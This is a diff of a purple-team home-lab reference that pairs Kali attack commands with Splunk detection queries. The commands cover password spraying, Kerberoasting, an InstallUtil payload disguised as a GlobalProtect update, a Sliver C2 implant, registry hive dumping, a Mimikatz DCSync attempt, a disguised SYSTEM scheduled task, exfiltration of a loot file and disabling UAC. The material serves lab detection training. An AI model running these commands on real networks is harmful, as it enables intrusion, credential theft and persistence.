@@ -1,4 +1,4 @@
-# Purple Team Home Lab — Commands & SPL Reference
+# Purple Team Home Lab - Commands & SPL Reference
 
 **Domain:** MARVEL.LOCAL  
 **DC:** 192.168.182.135 (HYDRA-DC)  
@@ -18,7 +18,7 @@
 4. SPIDERMAN
 5. Kali
 
-### Kali — preparation
+### Kali - preparation
 ```bash
 # Sliver server
 sudo sliver-server
@@ -32,7 +32,7 @@ chmod 777 /tmp/share
 sudo impacket-smbserver share /tmp/share -smb2support -username kali -password kali
 ```
 
-### Windows machines — verification
+### Windows machines - verification
 ```powershell
 Get-Service SplunkForwarder
 Get-Service Sysmon64
@@ -41,7 +41,7 @@ Get-MpComputerStatus | Select-Object AntivirusEnabled, RealTimeProtectionEnabled
 w32tm /resync /force
 ```
 
-### Splunk — verification
+### Splunk - verification
 ```spl
 | metadata type=hosts
 | table host, recentTime
@@ -49,14 +49,14 @@ w32tm /resync /force
 
 ---
 
-## SEGMENT 1 — RECONNAISSANCE
+## SEGMENT 1 - RECONNAISSANCE
 
-### DC — AD users
+### DC - AD users
 ```powershell
 Get-ADUser -Filter * -Properties MemberOf | Select-Object SamAccountName, @{N="Groups";E={$_.MemberOf -join ", "}}
 ```
 
-### Kali — Network sweep
+### Kali - Network sweep
 ```bash
 nmap -sV 192.168.182.0/24
 ```
@@ -82,16 +82,16 @@ cd ~/kerbrute
 impacket-GetNPUsers MARVEL.LOCAL/ -dc-ip 192.168.182.135 -no-pass -usersfile users_clean.txt
 ```
 
-### Certipy — AD CS discovery
+### Certipy - AD CS discovery
 ```bash
 certipy-ad find -u fcastle@MARVEL.LOCAL -p Password1 -dc-ip 192.168.182.135
 ```
 
 ---
 
-## SEGMENT 2 — PASSWORD SPRAYING
+## SEGMENT 2 - PASSWORD SPRAYING
 
-### Pre-spray — lockout policy
+### Pre-spray - lockout policy
 ```bash
 nxc smb 192.168.182.135 -u fcastle -p Password1 --pass-pol
 ```
@@ -108,7 +108,7 @@ bloodhound-python -c All -u fcastle -p Password1 -d MARVEL.LOCAL -ns 192.168.182
 ls -la *.json
 ```
 
-### Splunk — password spray detection
+### Splunk - password spray detection
 ```spl
 index=main source="WinEventLog:Security" EventCode=4771
 | rex field=Message "Client Address:\s*::ffff:(?<src_ip>[^\r\n]+)"
@@ -117,7 +117,7 @@ index=main source="WinEventLog:Security" EventCode=4771
 | sort - _time
 ```
 
-### Splunk — successful authentication (spray hit)
+### Splunk - successful authentication (spray hit)
 ```spl
 index=main source="WinEventLog:Security" EventCode=4768
 | rex field=Message "Client Address:\s*::ffff:(?<src_ip>[^\r\n]+)"
@@ -126,7 +126,7 @@ index=main source="WinEventLog:Security" EventCode=4768
 | sort - _time
 ```
 
-### Splunk — spray detection (several users from one IP in a short window)
+### Splunk - spray detection (several users from one IP in a short window)
 ```spl
 index=main source="WinEventLog:Security" EventCode=4771
 | rex field=Message "Client Address:\s*::ffff:(?<src_ip>[^\r\n]+)"
@@ -139,9 +139,9 @@ index=main source="WinEventLog:Security" EventCode=4771
 
 ---
 
-## SEGMENT 3 — EXECUTION (LOLBins)
+## SEGMENT 3 - EXECUTION (LOLBins)
 
-### Kali — Build the .NET payload
+### Kali - Build the .NET payload
 ```bash
 cat > /tmp/Punisher.cs << 'EOF'
 using System;
@@ -160,19 +160,19 @@ public class Punisher : Installer
 EOF
 ```
 
-### Kali — Compile
+### Kali - Compile
 ```bash
 mcs -target:library -r:/usr/lib/mono/4.5/System.Configuration.Install.dll /tmp/Punisher.cs -out:/tmp/share/GlobalProtect_Update.dll
 ```
 
-### THEPUNISHER — download and run (CMD)
+### THEPUNISHER - download and run (CMD)
 ```cmd
 copy \\192.168.182.133\share\GlobalProtect_Update.dll C:\Temp\GlobalProtect_Update.dll
 C:\Windows\Microsoft.NET\Framework64\v4.0.30319\InstallUtil.exe /logfile= /LogToConsole=false /U C:\Temp\GlobalProtect_Update.dll
 type C:\Temp\pwned.txt
 ```
 
-### Splunk — InstallUtil detection
+### Splunk - InstallUtil detection
 ```spl
 index=main source="WinEventLog:Security" EventCode=4688 host=THEPUNISHER
 | rex field=Message "New Process Name:\s*(?<process>[^\r\n]+)"
@@ -182,7 +182,7 @@ index=main source="WinEventLog:Security" EventCode=4688 host=THEPUNISHER
 | sort - _time
 ```
 
-### Splunk — Parent-child chain (Sysmon)
+### Splunk - Parent-child chain (Sysmon)
 ```spl
 index=main source="WinEventLog:Microsoft-Windows-Sysmon/Operational" EventCode=1 host=THEPUNISHER
 | rex field=Message "ParentImage:\s*(?<parent>[^\r\n]+)"
@@ -195,20 +195,20 @@ index=main source="WinEventLog:Microsoft-Windows-Sysmon/Operational" EventCode=1
 
 ---
 
-## SEGMENT 4 — KERBEROASTING
+## SEGMENT 4 - KERBEROASTING
 
-### Kali — GetUserSPNs
+### Kali - GetUserSPNs
 ```bash
 impacket-GetUserSPNs MARVEL.LOCAL/fcastle:Password1 -dc-ip 192.168.182.135 -request
 impacket-GetUserSPNs MARVEL.LOCAL/fcastle:Password1 -dc-ip 192.168.182.135 -request -outputfile /tmp/kerberoast.hashes
 ```
 
-### Kali — Hashcat crack
+### Kali - Hashcat crack
 ```bash
 hashcat -m 13100 /tmp/kerberoast.hashes /usr/share/wordlists/rockyou.txt --force
 ```
 
-### Splunk — Kerberoasting detection (RC4 enc type)
+### Splunk - Kerberoasting detection (RC4 enc type)
 ```spl
 index=main source="WinEventLog:Security" EventCode=4769
 | rex field=Message "Account Name:\s*(?<username>[^\r\n]+)"
@@ -223,9 +223,9 @@ index=main source="WinEventLog:Security" EventCode=4769
 
 ---
 
-## SEGMENT 5 — LATERAL MOVEMENT (Sliver C2)
+## SEGMENT 5 - LATERAL MOVEMENT (Sliver C2)
 
-### Kali — Sliver setup (if not already running)
+### Kali - Sliver setup (if not already running)
 ```bash
 sudo sliver-server
 ```
@@ -236,12 +236,12 @@ jobs
 mtls --lport 443
 ```
 
-### THEPUNISHER — Run the implant (CMD as Administrator)
+### THEPUNISHER - Run the implant (CMD as Administrator)
 ```cmd
 C:\Temp\GlobalProtect_Update.exe
 ```
 
-### Sliver console — session verification
+### Sliver console - session verification
 ```
 sessions
 use <session_id>
@@ -249,7 +249,7 @@ whoami
 pwd
 ```
 
-### Sliver shell — connectivity test to the DC
+### Sliver shell - connectivity test to the DC
 ```
 shell
 ```
@@ -258,7 +258,7 @@ Test-NetConnection -ComputerName 192.168.182.135 -Port 445
 Test-NetConnection -ComputerName 192.168.182.135 -Port 135
 ```
 
-### Splunk — C2 beaconing detection
+### Splunk - C2 beaconing detection
 ```spl
 index=main source="WinEventLog:Microsoft-Windows-Sysmon/Operational" EventCode=3 host=THEPUNISHER
 | rex field=Message "Image:\s*(?<process>[^\r\n]+)"
@@ -271,14 +271,14 @@ index=main source="WinEventLog:Microsoft-Windows-Sysmon/Operational" EventCode=3
 
 ---
 
-## SEGMENT 6 — CREDENTIAL DUMPING
+## SEGMENT 6 - CREDENTIAL DUMPING
 
-### Sliver shell — SMB auth to the DC
+### Sliver shell - SMB auth to the DC
 ```cmd
 net use \\192.168.182.135\IPC$ /user:MARVEL\fcastle Password1
 ```
 
-### Sliver shell — Registry hive dump
+### Sliver shell - Registry hive dump
 ```cmd
 reg save HKLM\SAM C:\Temp\sam.hive /y        # succeeded
 reg save HKLM\SYSTEM C:\Temp\system.hive /y  # ACCESS DENIED, see below
@@ -290,7 +290,7 @@ Why only that one fails is not established. See the note in Phase 6 of
 [`02_attack_playbook.md`](02_attack_playbook.md). Without that hive there is no bootkey, so
 the SAM hashes cannot be decrypted.
 
-### Sliver shell — copy to Kali
+### Sliver shell - copy to Kali
 ```cmd
 net use \\192.168.182.133\share /user:kali kali
 cmd /c copy C:\Temp\sam.hive \\192.168.182.133\share\sam.hive
@@ -298,20 +298,20 @@ cmd /c copy C:\Temp\security.hive \\192.168.182.133\share\security.hive
 # no system.hive to copy
 ```
 
-### Kali — Secretsdump
+### Kali - Secretsdump
 ```bash
 sudo impacket-secretsdump -sam /tmp/share/sam.hive -security /tmp/share/security.hive LOCAL
 # Result: "Either the SYSTEM hive or bootkey is required for local parsing, check help"
 # No hashes recovered.
 ```
 
-### DCSync — attempt (blocked)
+### DCSync - attempt (blocked)
 ```cmd
 # Mimikatz, blocked by AMSI before execution
 C:\Temp\mimikatz.exe "privilege::debug" "lsadump::dcsync /user:krbtgt /domain:MARVEL.LOCAL" "exit"
 ```
 
-### Splunk — registry hive dump detection
+### Splunk - registry hive dump detection
 ```spl
 index=main source="WinEventLog:Security" EventCode=4688 host=THEPUNISHER
 | rex field=Message "Process Command Line:\s*(?<cmdline>[^\r\n]+)"
@@ -320,7 +320,7 @@ index=main source="WinEventLog:Security" EventCode=4688 host=THEPUNISHER
 | sort - _time
 ```
 
-### Splunk — Defender blokade (Mimikatz)
+### Splunk - Defender blokade (Mimikatz)
 ```spl
 index=main source="WinEventLog:Microsoft-Windows-Windows Defender/Operational"
   (EventCode=1116 OR EventCode=1117)
@@ -331,15 +331,15 @@ index=main source="WinEventLog:Microsoft-Windows-Windows Defender/Operational"
 
 ---
 
-## SEGMENT 7 — PERSISTENCE
+## SEGMENT 7 - PERSISTENCE
 
-### Sliver shell — Kreiranje scheduled task
+### Sliver shell - Kreiranje scheduled task
 ```cmd
 schtasks /create /tn "WindowsUpdateService" /tr "C:\Temp\GlobalProtect_Update.exe" /sc onlogon /ru SYSTEM /f
 schtasks /query /tn "WindowsUpdateService"
 ```
 
-### Splunk — scheduled task detection
+### Splunk - scheduled task detection
 ```spl
 index=main source="WinEventLog:Security" EventCode=4698 host=THEPUNISHER
 | rex field=Message "Task Name:\s*(?<taskname>[^\r\n]+)"
@@ -349,7 +349,7 @@ index=main source="WinEventLog:Security" EventCode=4698 host=THEPUNISHER
 | sort - _time
 ```
 
-### Splunk — task from a suspicious path
+### Splunk - task from a suspicious path
 ```spl
 index=main source="WinEventLog:Security" EventCode=4698
 | rex field=Message "Task Name:\s*(?<taskname>[^\r\n]+)"
@@ -361,25 +361,25 @@ index=main source="WinEventLog:Security" EventCode=4698
 
 ---
 
-## SEGMENT 8 — C2 + EXFILTRATION
+## SEGMENT 8 - C2 + EXFILTRATION
 
-### Sliver shell — Create the loot file
+### Sliver shell - Create the loot file
 ```cmd
 echo "Top secret data: customer database backup" > C:\Temp\loot.txt
 ```
 
-### Sliver console — exfiltration
+### Sliver console - exfiltration
 ```
 exit
 download C:\\Temp\\loot.txt
 ```
 
-### Kali — verification
+### Kali - verification
 ```bash
 cat ~/loot.txt
 ```
 
-### Splunk — Beaconing pattern
+### Splunk - Beaconing pattern
 ```spl
 index=main source="WinEventLog:Microsoft-Windows-Sysmon/Operational" EventCode=3
 | rex field=Message "Image:\s*(?<process>[^\r\n]+)"
@@ -392,7 +392,7 @@ index=main source="WinEventLog:Microsoft-Windows-Sysmon/Operational" EventCode=3
 | where avg_count > 0.5 AND stdev_count < 1
 ```
 
-### Splunk — long-running connections from user-space
+### Splunk - long-running connections from user-space
 ```spl
 index=main source="WinEventLog:Microsoft-Windows-Sysmon/Operational" EventCode=3
 | rex field=Message "Image:\s*(?<process>[^\r\n]+)"
@@ -408,7 +408,7 @@ index=main source="WinEventLog:Microsoft-Windows-Sysmon/Operational" EventCode=3
 
 ## UNIVERSAL SPL CHEAT SHEET
 
-### Svi hostovi — status
+### Svi hostovi - status
 ```spl
 | metadata type=hosts
 | table host, recentTime
@@ -505,7 +505,7 @@ sudo sliver-server
 # mtls --lport 443
 ```
 
-### SMB share — port already in use
+### SMB share - port already in use
 ```bash
 sudo kill -9 $(sudo lsof -t -i:445)
 mkdir -p /tmp/share
@@ -567,7 +567,7 @@ john /tmp/kerberoast.hashes --wordlist=/usr/share/wordlists/rockyou.txt
 
 ---
 
-## LAB CONFIGURATION — NOTES
+## LAB CONFIGURATION - NOTES
 
 ### GPO that must be configured
 | Policy | Lokacija | Setting |
@@ -582,13 +582,13 @@ john /tmp/kerberoast.hashes --wordlist=/usr/share/wordlists/rockyou.txt
 Add-MpPreference -ExclusionPath "C:\Temp"
 ```
 
-### UAC — disabled on THEPUNISHER
+### UAC - disabled on THEPUNISHER
 ```
 HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\System
 EnableLUA = 0
 ```
 
-### Sysmon config — Purple Lab dodaci
+### Sysmon config - Purple Lab dodaci
 ```xml
 <!-- NetworkConnect include sekcija -->
 <Image condition="begin with">C:\Temp\</Image>
